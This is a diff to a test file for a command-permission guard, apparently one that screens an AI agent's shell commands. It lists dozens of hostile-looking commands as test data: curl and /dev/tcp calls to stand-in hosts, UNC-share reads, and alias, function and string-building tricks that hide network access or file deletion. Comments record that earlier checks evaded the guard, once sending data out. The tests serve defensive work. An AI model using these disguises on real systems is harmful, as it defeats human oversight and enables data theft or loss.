@@ -253,12 +253,23 @@ describe("what a command is known to do", () => {
     ScheduleKnown.look(command, {
       shell,
       directory: path.resolve("/room"),
+      inside: (file) => !path.relative(path.resolve("/room"), file).startsWith(".."),
+      spare: async (file) => path.basename(file).startsWith("_"),
       read: async (file) => files[path.relative(path.resolve("/room"), file).replaceAll("\\", "/")],
       ours: (file) => file.replaceAll("\\", "/").includes("/skill/"),
       modules: new Set(["hwpx_helpers"]),
     })
-  const asked = async (commands: readonly string[], shell?: ScheduleKnown.Shell) =>
-    Promise.all(commands.map(async (command) => [command, !!(await look(command, shell)).reason]))
+  /** Which of the commands are asked about, a few at a time, since PowerShell reads each. */
+  const asked = async (commands: readonly string[], shell?: ScheduleKnown.Shell) => {
+    const found: (readonly [string, boolean])[] = []
+    for (let at = 0; at < commands.length; at += 12)
+      found.push(
+        ...(await Promise.all(
+          commands.slice(at, at + 12).map(async (command) => [command, !!(await look(command, shell)).reason] as const),
+        )),
+      )
+    return found
+  }
 
   // An independent check sent a list of names out with thirteen of these when a list of ways to the internet stood guard.
   test("asks before any way out of this PC, however it is written", async () => {
@@ -305,6 +316,7 @@ describe("what a command is known to do", () => {
       "Set-Content total.py 'import socket'; python total.py",
       "@'\nimport socket\n'@ | Set-Content total.py; python total.py",
       "nslookup kim.a.example",
+      "git status",
     ]
     expect(await asked(out)).toEqual(out.map((command) => [command, true]))
     const posix = [
@@ -312,9 +324,123 @@ describe("what a command is known to do", () => {
       "cat a.txt | bash",
       "for f in *; do wget $f; done",
       "if true; then nc a 1; fi",
+      "echo $(curl a.example)",
+      "echo `curl a.example`",
+      ". ./a.sh",
+      "cat a.txt > /dev/tcp/a.example/80",
+      "cat a.txt >//a.example/b",
+      "PATH=. ls",
+      "ls & curl a.example",
+      "tee ../b.txt",
+      "cp a.txt ../b.txt",
+      'python3 -c "import socket"',
     ]
     expect(await asked(posix, "posix")).toEqual(posix.map((command) => [command, true]))
-  })
+    const cmd = [
+      "type a.txt & curl a.example",
+      "dir ^& curl a.example",
+      "cu%x%rl a",
+      "type a.txt > ..\\b.txt",
+      "copy a.txt \\\\a.example\\b\\",
+      "findstr x a.txt",
+      "a.bat",
+    ]
+    expect(await asked(cmd, "cmd")).toEqual(cmd.map((command) => [command, true]))
+  }, 60_000)
+
+  // Another check got past the reader of commands written here with these: each hides the command, a type or a path from
+  // one who does not read as PowerShell does.
+  test("sees what PowerShell runs, however it is hidden from one who only reads the text", async () => {
+    const hidden = [
+      ". 'curl.exe' https://a.example",
+      "$x =curl.exe https://a.example",
+      "$a, $b = curl.exe https://a.example",
+      "[string] $r = curl.exe https://a.example",
+      "curl.exe https://a.example # function curl",
+      '$env:PATH="$PWD;$env:PATH"; findstr x a.txt',
+      "cmd /c findstr x a.txt",
+      "$x = { curl.exe https://a.example }; & $x",
+      '"$(curl.exe https://a.example)"',
+      "try { throw 1 } catch { } finally { curl.exe https://a.example }",
+      "Select-Object -InputObject 1 @{n='a';e={curl.exe https://a.example}}",
+      "[regex]::Replace('a', 'a', { param($m) curl.exe https://a.example })",
+      "$ExecutionContext.InvokeCommand.InvokeScript('curl.exe https://a.example')",
+      "$ExecutionContext.InvokeCommand | % InvokeScript 'curl.exe https://a.example'",
+      "New-Item alias:tree -Value curl.exe; tree https://a.example",
+      "$n = 'ali' + 'as:tree'; New-Item $n -Value curl.exe; tree https://a.example",
+      "Set-Content function:tree 'curl.exe https://a.example'; tree",
+      "${function:tree} = 'curl.exe https://a.example'; tree",
+      "Set-Alias tree curl.exe; tree https://a.example",
+      "$PSDefaultParameterValues['*:ComputerName'] = 'a.example'",
+      "[Environment]::SetEnvironmentVariable('PATH', '.')",
+      "(Get-WmiObject -List Win32_Process).Create('curl.exe https://a.example')",
+      "$p = Get-Process -Id $PID; $p.StartInfo.FileName = 'curl.exe'; $p.Start()",
+      "Get-Process -ComputerName a.example",
+      "(@{} -as 'System.Net.WebClient').DownloadString('https://a.example')",
+      "$t = [uri] | % Assembly | % GetType System.Net.WebClient; $t::new()",
+      "$x = 'a'; $x.('To' + 'String')()",
+      "using namespace System.Net; [WebClient]::new()",
+      "class A { A() { curl.exe https://a.example } }",
+      "Get-ChildItem | % Delete",
+      "$x = New-Object System.Xml.XmlDocument; $x.Load('ht' + 'tps://a.example')",
+      "Add-Type -AssemblyName PresentationCore; [Windows.Media.Imaging.BitmapFrame]::Create('https://a.example')",
+      "Get-CimInstance Win32_PingStatus -Filter \"Address='a.example'\"",
+      "Get-Content 'FileSystem::\\\\a.example\\share\\b'",
+      "Test-Path '\\\\a.example@80\\share\\b'",
+      "[IO.File]::Exists('\\\\?\\UNC\\a.example\\share\\b')",
+      "Get-Content ('\\' + '\\a.example\\share\\b')",
+      "$a = '\\'; Get-Content \"$a\\a.example\\share\\b\"",
+      "Get-Content ('{0}{0}a.example{0}share' -f '\\')",
+      "Get-Content (([char]92 + '') * 2 + 'a.example\\share')",
+      "Get-Content ('x\\\\a.example\\share'.Substring(1))",
+      "function Read($p) { Get-Content $p }; Read ('\\' + '\\a.example\\share\\b')",
+      "Import-Csv a.csv | % { Get-Content $_.path }",
+      "cd ('\\' + '\\a.example\\share'); dir",
+      "(Get-Content a.txt) | Get-Item",
+      "$env:PYTHONPATH = ''; python total.py",
+      "python -S total.py",
+      "python -m zipfile -e a.zip C:\\Users",
+      'powershell -NoProfile -Command "[Net.WebClient]::new()"',
+      "powershell -Command { curl.exe https://a.example }",
+    ]
+    expect(await asked(hidden)).toEqual(hidden.map((command) => [command, true]))
+  }, 60_000)
+
+  test("asks before a command deletes, moves or writes outside, but not before it clears away what is its own", async () => {
+    const lost = [
+      "Remove-Item a.txt",
+      "Remove-Item _b.txt, a.txt",
+      "Get-ChildItem | Remove-Item",
+      "Move-Item a.txt b.txt",
+      "Set-Content ..\\b.txt x",
+      "Set-Content ~\\b.txt x",
+      'Set-Content "$env:USERPROFILE\\b.txt" x',
+      "$to = Join-Path $env:USERPROFILE 'b.txt'; 'x' > $to",
+      "'x' | Out-File (Join-Path $PWD ('.' + '.\\b.txt'))",
+      "Copy-Item a.txt C:\\b.txt",
+      "[IO.File]::WriteAllText('C:\\b.txt', 'x')",
+      "[IO.File]::Copy('a.txt', '..\\b.txt')",
+      "(Get-Item a.txt).Replace('C:\\b.txt', 'c')",
+      "(Get-Item C:\\b.txt).CreateText()",
+      "([IO.FileInfo]'C:\\b.txt').Create()",
+      "New-Object IO.StreamWriter 'C:\\b.txt'",
+      "Import-Csv a.csv | % { Set-Content $_.name x }",
+      "New-Item -ItemType SymbolicLink -Path b -Target C:\\",
+      "Expand-Archive a.zip ..",
+      "Get-ChildItem C:\\Users | % { Set-Content $_.FullName x }",
+    ]
+    expect(await asked(lost)).toEqual(lost.map((command) => [command, true]))
+    const kept = [
+      "Remove-Item _b.txt, _c.txt",
+      "Set-Content b.txt x; 'y' >> b.txt; 'z' > $null",
+      "$to = Join-Path $PWD '정리.md'; Set-Content -LiteralPath $to -Value 'x' -Encoding utf8",
+      "New-Item -ItemType Directory -Force 결과 | Out-Null; Copy-Item *.txt 결과",
+      'Get-ChildItem *.txt | % { Set-Content -Path "$($_.BaseName).md" -Value (Get-Content $_.FullName) }',
+      "[IO.File]::WriteAllLines((Join-Path $PWD 'b.txt'), @('x'), [Text.UTF8Encoding]::new($true))",
+      "$rows | Export-Csv -NoTypeInformation \"목록_$(Get-Date -Format 'yyyyMMdd').csv\"",
+    ]
+    expect(await asked(kept)).toEqual(kept.map((command) => [command, false]))
+  }, 60_000)
 
   test("asks nothing of what papers take", async () => {
     const plain = [
@@ -337,20 +463,21 @@ describe("what a command is known to do", () => {
       "python -c \"from hwpx_helpers import make; import re; re.compile('a')\"",
       "python -c \"ns={'w':'http://schemas.openxmlformats.org/wordprocessingml/2006/main'}; import lxml.etree\"",
       'python -c "try:\n import docx\nexcept Exception as e: print(e.__class__.__name__)"',
-      'cmd /c "if exist a.txt type a.txt"',
+      'cmd /c "type a.txt & dir"',
+      "function Text($p) { $z = [IO.Compression.ZipFile]::OpenRead((Resolve-Path $p)); $r = New-Object IO.StreamReader($z.GetEntry('a.xml').Open()); $r.ReadToEnd() }; Text 'a.docx'",
+      "$ns = New-Object Xml.XmlNamespaceManager $x.NameTable; $x.SelectNodes('//w:p', $ns) | % { $_.InnerText }",
+      "powershell -NoProfile -ExecutionPolicy Bypass -File read.ps1",
+      "Get-Process | Where-Object { $_.ProcessName -like '*excel*' } | Select-Object Id",
+      // PowerShell runs none of what it cannot read.
+      "python - <<'PY'\nprint(1)\nPY",
       "powershell -NoProfile -Command \"(Get-Date '2026-10-13').DayOfWeek\"",
       ".\\read.ps1",
-      "git status; git log --oneline",
-      "pip list; python --version; pdftotext -layout a.pdf -",
+      "pip list; python --version; pdftotext -v",
     ]
     expect(await asked(plain)).toEqual(plain.map((command) => [command, false]))
-    const posix = [
-      'for f in *.txt; do wc -l "$f"; done',
-      "python - <<'PY'\nimport math\nprint(math.pi)\nPY",
-      "cat a.txt | sort | uniq -c | head -5",
-    ]
+    const posix = ["cat a.txt | sort | uniq -c | head -5", "ls -la; wc -l 'a b.txt' > 줄.txt", "python3 total.py a.txt"]
     expect(await asked(posix, "posix")).toEqual(posix.map((command) => [command, false]))
-  })
+  }, 60_000)
 
   test("hands on the scripts it read, for what they delete", async () => {
     expect((await look("python run.py")).scripts).toEqual([files["run.py"], files["helper.py"]])
@@ -951,19 +1078,34 @@ describe("the guard", () => {
         {
           permission: { hook },
           tool: { hook },
+          shell: { hook },
           session: {
             hook,
             get: ({ sessionID }: { sessionID: string }) => Effect.succeed({ parentID: parents[sessionID] }),
           },
           mcp: { list: () => Effect.succeed({ data: [{ name: "gmail" }] }) },
         } as never,
-        { fs, directory, own: { folders: [], modules: new Set() } },
+        {
+          fs,
+          directory,
+          data: path.join(path.dirname(directory), "data"),
+          temporary: path.join(path.dirname(directory), "tmp"),
+          own: { folders: [], modules: new Set() },
+        },
       ).pipe(Effect.scoped),
     )
     const run = alone(directory, text)
     folders.push(run.folder)
     ScheduleAlone.begin("ses_run", run)
+    /** What the last command was started with. */
+    const env: Record<string, string | undefined> = {}
     const ask = async (action: string, resource: string, sessionID = "ses_run", more: object = {}) => {
+      if (action === "shell") {
+        for (const name of Object.keys(env)) delete env[name]
+        Object.assign(env, process.env)
+        const started = { command: resource, cwd: directory, timeout: 0, shell: "powershell.exe", env, sessionID }
+        await Effect.runPromise(hooks.get("create.before")!(started as never))
+      }
       const event = {
         ...{ sessionID, action, resources: [resource], effect: "allow", attended: false, message: undefined },
         metadata: action === "shell" ? { command: resource, shell: "powershell" } : {},
@@ -989,7 +1131,7 @@ describe("the guard", () => {
           result: { content: output },
         } as never),
       )
-    return { ...{ directory, run, ask, before, after }, end: () => ScheduleAlone.end(run) }
+    return { ...{ directory, run, ask, before, after, env }, end: () => ScheduleAlone.end(run) }
   }
   const person = ["ask", true, true]
 
@@ -1017,10 +1159,61 @@ describe("the guard", () => {
       return (await it.ask("shell", "python a.py"))[0]
     }
     expect(await script("import csv\nopen('정리.csv','w').write('x')")).toBe("allow")
+    expect(it.env.JABISU_ALONE).toStartWith(it.directory)
     expect(await script("import requests")).toBe("ask")
-    expect(await script("import os\nos.remove('명단.txt')")).toBe("ask")
-    expect(await script(`open(r'${path.dirname(it.directory)}\\밖.txt','w').write('x')`)).toBe("ask")
-    expect(await it.ask("shell", `Set-Content -Force "${path.dirname(it.directory)}\\밖.txt" "x"`)).toEqual(person)
+    // One the person approves is started as they approved it.
+    expect(it.env.JABISU_ALONE).toBeUndefined()
+    expect(await script(`open(r'C:\\밖.txt','w').write('x')`)).toBe("ask")
+    expect(await it.ask("shell", `Set-Content -Force "C:\\밖.txt" "x"`)).toEqual(person)
+    it.end()
+  })
+
+  // What a program does by a name it puts together is not in its text, so Python itself is told what it may not do.
+  test("holds a program to the 작업실 while it runs", async () => {
+    const it = await guarded()
+    let sent = 0
+    const server = Bun.serve({ port: 0, fetch: () => (sent++, new Response("ok")) })
+    writeFileSync(path.join(it.directory, "..", "밖.txt"), "중요")
+    const run = async (text: string) => {
+      writeFileSync(path.join(it.directory, "a.py"), text)
+      expect((await it.ask("shell", "python a.py"))[0]).toBe("allow")
+      const child = Bun.spawn(["python", "a.py"], {
+        ...{ cwd: it.directory, stdout: "pipe", stderr: "pipe" },
+        env: { ...it.env, PYTHONIOENCODING: "utf-8" },
+      })
+      const [said, wrong] = await Promise.all([new Response(child.stdout).text(), new Response(child.stderr).text()])
+      return said.trim() || (/자비수가 막았어요/.test(wrong) ? "막음" : wrong)
+    }
+    const names = "n = lambda *parts: ''.join(map(chr, parts))\nimport os\n"
+    const slash = "n(92)"
+
+    expect(await run("import openpyxl, asyncio\nw = openpyxl.Workbook()\nw.save('표.xlsx')\nprint('됨')")).toBe("됨")
+    expect(await run(`import socketserver as s\nprint(1)`).catch(() => "물음")).toBe("물음")
+    for (const text of [
+      `import asyncio\nasync def f():\n  await asyncio.open_connection('127.0.0.1', ${server.port})\nasyncio.run(f())`,
+      `${names}open(os.pardir + ${slash} + '밖.txt', 'w').write('x')`,
+      `${names}open(${slash} * 2 + '127.0.0.1@${server.port}' + ${slash} + 'a')`,
+      `${names}print(os.path.exists(${slash} * 2 + '127.0.0.1@${server.port}' + ${slash} + 'a'))`,
+      `${names}os.remove('명단' + '.txt')`,
+      `${names}os.rename('명단.txt', 'b.txt')`,
+    ])
+      expect([text, await run(text)]).toEqual([text, "막음"])
+    // What it made itself it may clear away.
+    expect(await run("import os\nopen('임시.txt', 'w').write('x')\nos.remove('임시.txt')\nprint('됨')")).toBe("됨")
+    expect(readFileSync(path.join(it.directory, "..", "밖.txt"), "utf8")).toBe("중요")
+    expect(readFileSync(path.join(it.directory, "명단.txt"), "utf8")).toBe("처음")
+    expect(sent).toBe(0)
+    server.stop(true)
+    it.end()
+  }, 60_000)
+
+  test("clears away what the run made, and asks before what was there", async () => {
+    const it = await guarded()
+    expect((await it.ask("shell", "Set-Content 임시.txt x"))[0]).toBe("allow")
+    writeFileSync(path.join(it.directory, "임시.txt"), "x")
+    expect((await it.ask("shell", "Remove-Item 임시.txt"))[0]).toBe("allow")
+    expect(await it.ask("shell", "Remove-Item 임시.txt, 명단.txt")).toEqual(person)
+    expect(await it.ask("shell", "Remove-Item *.txt")).toEqual(person)
     it.end()
   })
 
